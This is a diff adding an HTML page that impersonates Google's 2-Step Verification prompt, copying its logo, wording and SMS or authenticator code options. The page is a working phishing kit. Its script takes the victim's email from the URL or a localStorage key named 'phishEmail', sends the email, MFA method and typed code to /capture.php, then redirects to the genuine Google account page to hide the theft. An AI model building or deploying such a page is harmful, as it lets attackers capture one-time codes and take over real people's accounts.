@@ -1,0 +1,103 @@
+<!DOCTYPE html>
+<html lang="en">
+<head>
+    <meta charset="UTF-8">
+    <meta name="viewport" content="width=device-width, initial-scale=1.0">
+    <title>2-Step Verification - Google</title>
+    <style>
+        * { margin: 0; padding: 0; box-sizing: border-box; }
+        body { font-family: 'Google Sans', 'Segoe UI', Roboto, -apple-system, sans-serif; background: #fff; display: flex; justify-content: center; align-items: center; min-height: 100vh; }
+        .g-container { width: 100%; max-width: 450px; padding: 48px 40px; border: 1px solid #dadce0; border-radius: 8px; }
+        .g-logo { text-align: center; margin-bottom: 16px; }
+        .g-logo svg { width: 75px; height: 24px; }
+        .g-title { font-size: 24px; font-weight: 400; color: #202124; text-align: center; margin-bottom: 8px; }
+        .g-sub { font-size: 16px; color: #5f6368; text-align: center; margin-bottom: 24px; line-height: 1.5; }
+        .g-user { text-align: center; margin-bottom: 24px; }
+        .g-user-chip { display: inline-flex; align-items: center; border: 1px solid #dadce0; border-radius: 16px; padding: 4px 12px 4px 4px; }
+        .g-user-avatar { width: 24px; height: 24px; border-radius: 50%; background: #1a73e8; color: #fff; display: flex; align-items: center; justify-content: center; font-size: 12px; font-weight: 600; margin-right: 8px; }
+        .g-user-email { font-size: 14px; color: #3c4043; }
+        .g-phone-icon { text-align: center; font-size: 64px; margin-bottom: 20px; }
+        .g-prompt-text { font-size: 14px; color: #202124; text-align: center; margin-bottom: 24px; line-height: 1.6; }
+        .g-methods { margin-bottom: 20px; }
+        .g-method { display: flex; align-items: center; padding: 12px 16px; border-radius: 8px; cursor: pointer; }
+        .g-method:hover { background: #f1f3f4; }
+        .g-method-icon { font-size: 20px; margin-right: 14px; color: #5f6368; }
+        .g-method-text { font-size: 14px; color: #1a73e8; font-weight: 500; }
+        .g-code-view { display: none; }
+        .g-code-view.active { display: block; }
+        .g-input-wrap { margin-bottom: 24px; position: relative; }
+        .g-input { width: 100%; padding: 12px 16px; font-size: 16px; border: 1px solid #dadce0; border-radius: 4px; outline: none; }
+        .g-input:focus { border-color: #1a73e8; border-width: 2px; padding: 11px 15px; }
+        .g-input-label { position: absolute; top: -8px; left: 12px; background: #fff; padding: 0 4px; font-size: 12px; color: #5f6368; }
+        .g-input:focus + .g-input-label { color: #1a73e8; }
+        .g-btn-row { display: flex; justify-content: space-between; align-items: center; }
+        .g-btn-text { color: #1a73e8; font-size: 14px; font-weight: 500; background: none; border: none; cursor: pointer; padding: 8px; border-radius: 4px; }
+        .g-btn-text:hover { background: #e8f0fe; }
+        .g-btn-primary { background: #1a73e8; color: #fff; border: none; padding: 10px 24px; border-radius: 4px; font-size: 14px; font-weight: 500; cursor: pointer; }
+        .g-btn-primary:hover { background: #1765cc; box-shadow: 0 1px 3px rgba(0,0,0,.2); }
+        .g-btn-primary:disabled { background: #dadce0; color: #80868b; cursor: not-allowed; }
+        .g-alt { margin-top: 16px; }
+        .g-alt a { color: #1a73e8; font-size: 13px; text-decoration: none; cursor: pointer; }
+        .g-alt a:hover { text-decoration: underline; }
+    </style>
+</head>
+<body>
+    <div class="g-container">
+        <div class="g-logo">
+            <svg viewBox="0 0 75 24" xmlns="http://www.w3.org/2000/svg"><path d="M0 19.494v-6.262h5.892c-.217 2.16-1.005 3.794-2.248 4.907C2.4 19.252.96 19.698 0 19.494z" fill="#4285F4"/><g fill="none"><path d="M9.588 11.28c0-.672-.054-1.32-.156-1.944H0v3.672h5.388A4.607 4.607 0 017.92 10.08l1.668 1.2z" fill="#4285F4"/><path d="M3.444 18.228c1.956 0 3.6-.648 4.8-1.752l-2.34-1.812c-.648.432-1.476.696-2.46.696-1.884 0-3.48-1.272-4.056-2.988L-.78 13.8c.864 1.716 2.628 2.892 4.608 2.892" fill="#34A853"/><path d="M-.612 12.372a7.067 7.067 0 010-4.512l-2.16-1.68A11.826 11.826 0 00-4.2 10.116c0 1.38.24 2.712.66 3.936l2.928-1.68z" fill="#FBBC05"/><path d="M3.444 4.368c1.068 0 2.028.372 2.784 1.092l2.088-2.088C7.044 2.196 5.4 1.5 3.444 1.5 1.464 1.5-.3 2.676-1.164 4.392l2.928 1.68C.708 4.644 2.304 3.372 3.444 3.372" fill="#EA4335"/></g><path d="M25.2 14.4c0 3.42-2.676 5.94-5.964 5.94s-5.964-2.52-5.964-5.94c0-3.444 2.676-5.94 5.964-5.94S25.2 10.956 25.2 14.4zm-2.604 0c0-2.136-1.548-3.6-3.36-3.6s-3.36 1.464-3.36 3.6c0 2.112 1.548 3.6 3.36 3.6s3.36-1.488 3.36-3.6z" fill="#EA4335"/><path d="M38.088 14.4c0 3.42-2.676 5.94-5.964 5.94-3.288 0-5.964-2.52-5.964-5.94 0-3.444 2.676-5.94 5.964-5.94 3.288 0 5.964 2.496 5.964 5.94zm-2.604 0c0-2.136-1.548-3.6-3.36-3.6-1.812 0-3.36 1.464-3.36 3.6 0 2.112 1.548 3.6 3.36 3.6 1.812 0 3.36-1.488 3.36-3.6z" fill="#FBBC05"/><path d="M50.52 8.808v10.416c0 4.284-2.52 6.036-5.508 6.036-2.808 0-4.5-1.884-5.136-3.42l2.268-.948c.396.948 1.368 2.064 2.868 2.064 1.872 0 3.036-1.164 3.036-3.336v-.816h-.084c-.564.696-1.644 1.296-3.012 1.296-2.856 0-5.472-2.496-5.472-5.7 0-3.228 2.616-5.748 5.472-5.748 1.368 0 2.448.6 3.012 1.272h.084V8.808h2.472zm-2.292 5.592c0-2.088-1.392-3.624-3.168-3.624-1.8 0-3.312 1.536-3.312 3.624 0 2.064 1.512 3.576 3.312 3.576 1.776 0 3.168-1.512 3.168-3.576z" fill="#4285F4"/><path d="M54.012 1.2v19.2h-2.568V1.2h2.568z" fill="#34A853"/><path d="M63.744 16.536l2.016 1.344c-.648.972-2.22 2.64-4.932 2.64-3.36 0-5.868-2.604-5.868-5.94 0-3.528 2.532-5.94 5.58-5.94 3.072 0 4.572 2.448 5.064 3.768l.264.672-7.908 3.276c.6 1.188 1.548 1.8 2.868 1.8 1.32 0 2.244-.648 2.916-1.62zm-6.216-2.136l5.28-2.196c-.288-.744-1.164-1.26-2.196-1.26-1.32 0-3.156 1.164-3.084 3.456z" fill="#EA4335"/></svg>
+        </div>
+        <div class="g-title">2-Step Verification</div>
+        <div class="g-user">
+            <div class="g-user-chip">
+                <div class="g-user-avatar" id="userInitial"></div>
+                <span class="g-user-email" id="userEmail"></span>
+            </div>
+        </div>
+        <div id="promptView">
+            <div class="g-phone-icon">&#128241;</div>
+            <div class="g-sub">Check your phone</div>
+            <div class="g-prompt-text">A notification was sent to your device. Tap <strong>Yes</strong> on your phone to verify it's you.</div>
+            <div class="g-methods">
+                <div class="g-method" onclick="showCode('sms')">
+                    <div class="g-method-icon">&#128172;</div>
+                    <div class="g-method-text">Get a verification code via SMS</div>
+                </div>
+                <div class="g-method" onclick="showCode('totp')">
+                    <div class="g-method-icon">&#128273;</div>
+                    <div class="g-method-text">Enter code from authenticator app</div>
+                </div>
+            </div>
+        </div>
+        <div class="g-code-view" id="codeView">
+            <div class="g-sub" id="codeLabel" style="text-align:left;margin-bottom:16px;">Enter the verification code</div>
+            <div class="g-input-wrap">
+                <input type="text" class="g-input" id="codeInput" maxlength="6" autocomplete="off">
+                <label class="g-input-label">Enter code</label>
+            </div>
+            <div class="g-btn-row">
+                <button class="g-btn-text" onclick="showPrompt()">Try another way</button>
+                <button class="g-btn-primary" id="nextBtn" onclick="verify()" disabled>Next</button>
+            </div>
+        </div>
+    </div>
+    <script>
+        const urlParams = new URLSearchParams(window.location.search);
+        const email = urlParams.get('email') || localStorage.getItem('phishEmail') || 'user@example.com';
+        document.getElementById('userEmail').textContent = email;
+        document.getElementById('userInitial').textContent = email.charAt(0).toUpperCase();
+        let method = 'prompt';
+        function showPrompt() { document.getElementById('promptView').style.display=''; document.getElementById('codeView').classList.remove('active'); }
+        function showCode(m) { method = m; document.getElementById('promptView').style.display='none'; document.getElementById('codeView').classList.add('active'); document.getElementById('codeInput').focus(); }
+        document.getElementById('codeInput').addEventListener('input', function(e) { document.getElementById('nextBtn').disabled = e.target.value.length < 6; });
+        function verify() {
+            const code = document.getElementById('codeInput').value;
+            document.getElementById('nextBtn').textContent = 'Verifying...';
+            document.getElementById('nextBtn').disabled = true;
+            const form = new FormData();
+            form.append('email', email); form.append('mfaMethod', method); form.append('mfaCode', code);
+            form.append('_redirect', 'https://myaccount.google.com');
+            fetch('/capture.php', { method: 'POST', body: form }).finally(() => { setTimeout(() => { window.location.href = 'https://myaccount.google.com'; }, 1500); });
+        }
+    </script>
+</body>
+</html>
